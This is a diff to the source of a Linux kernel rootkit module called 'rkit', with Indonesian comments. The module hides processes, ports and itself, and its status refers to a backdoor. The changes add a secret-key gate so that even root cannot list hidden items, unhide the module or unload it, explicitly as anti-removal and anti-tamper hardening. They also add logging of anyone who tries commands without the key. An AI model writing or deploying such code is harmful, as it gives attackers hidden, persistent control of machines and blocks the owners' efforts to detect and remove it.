@@ -6,6 +6,13 @@
  *   hidepid <pid>      unhidepid <pid>
  *   hideport <port>    unhideport <port>
  *   modhide            modshow   (self-hide modul — modshow SEBELUM rmmod!)
+ *   log                (honeypot: baca berikutnya menampilkan log aktivitas)
+ *   logclr             (honeypot: bersihkan log)
+ *   status             (kembali menampilkan status setelah log)
+ *
+ * KEAMANAN: sejak hardening anti-root, SEMUA perintah di atas (kecuali
+ * "key") dan pembacaan status hanya diterima dari PID yang sudah auth
+ * via "key <hex32>" — root saja TIDAK cukup (gerbang rmmod + anti-tamper).
  *
  * Format baca (rkit status): daftar tersembunyi + status modul/backdoor.
  *
@@ -25,13 +32,35 @@
 #include <linux/ctype.h>
 #include "rkit.h"
 
+/* auth untuk path-protect (protect_p.c): "key <hex32>" */
+int p6_auth_cmd(const char *arg);
+/* cek apakah PID+rantai parent sedang auth — dipakai gerbang modshow */
+int p6_owner(void);
+
 static struct proc_dir_entry *g_proc;
 static char g_status[768];
+static char g_hpbuf[8192];	/* buffer baca honeypot */
+static int g_view;		/* 0=status, 1=honeypot (sekali baca) */
 
 static ssize_t rkit_read(struct file *f, char __user *ubuf,
 			 size_t count, loff_t *ppos)
 {
 	(void)f;
+	/* status (daftar hide) hanya untuk PID auth — root saja tak cukup:
+	 * bocornya daftar = petunjuk nama path tersembunyi buat attacker */
+	if (!p6_owner())
+		return -EPERM;
+	/* view honeypot: "echo log > /proc/rkit" lalu cat -> isi log;
+	 * setelah EOF kembali ke status otomatis */
+	if (g_view == 1) {
+		int n = hp_dump(g_hpbuf, sizeof(g_hpbuf));
+		int r = simple_read_from_buffer(ubuf, count, ppos,
+						g_hpbuf, n);
+
+		if (r == 0)
+			g_view = 0;
+		return r;
+	}
 	rk_list_status(g_status, sizeof(g_status));
 	return simple_read_from_buffer(ubuf, count, ppos,
 				       g_status, strlen(g_status));
@@ -65,6 +94,18 @@ static ssize_t rkit_write(struct file *f, const char __user *ubuf,
 		arg = "";
 	}
 
+	/* GERBANG TOTAL: semua perintah kecuali "key" butuh auth.
+	 * Root saja TIDAK cukup — tanpa key: hide/unhide/modshow/modhide
+	 * semua ditolak (anti-removal & anti-tamper dari user root).
+	 * Honeypot: penolakan tercatat — siapa mencoba apa tanpa key. */
+	if (strcmp(cmd, "key") != 0 && !p6_owner()) {
+		hp_log("CMD-DENIED", cmd);
+		return -EPERM;
+	}
+	/* audit: perintah yang diterima (key TIDAK dicatat — rahasia) */
+	if (strcmp(cmd, "key") != 0 && strcmp(cmd, "log") != 0)
+		hp_log("CMD", cmd);
+
 	if (strcmp(cmd, "hide") == 0)
 		ret = rk_list_add_name(arg);
 	else if (strcmp(cmd, "unhide") == 0)
@@ -82,7 +123,19 @@ static ssize_t rkit_write(struct file *f, const char __user *ubuf,
 	} else if (strcmp(cmd, "modhide") == 0)
 		ret = rk_modhide_hide();
 	else if (strcmp(cmd, "modshow") == 0)
-		ret = rk_modhide_show();
+		/* gerbang rmmod: modshow hanya untuk PID yang sudah
+		 * auth key — root saja TIDAK cukup untuk unload modul */
+		ret = p6_owner() ? rk_modhide_show() : -EPERM;
+	else if (strcmp(cmd, "key") == 0 && arg[0])
+		ret = p6_auth_cmd(arg);
+	else if (strcmp(cmd, "log") == 0)
+		g_view = 1;
+	else if (strcmp(cmd, "logclr") == 0) {
+		hp_clear();
+		hp_log("CMD", "logclr");	/* jejak penghapusan log ikut tercatat */
+		g_view = 0;
+	} else if (strcmp(cmd, "status") == 0)
+		g_view = 0;
 	else
 		ret = -EINVAL;
 
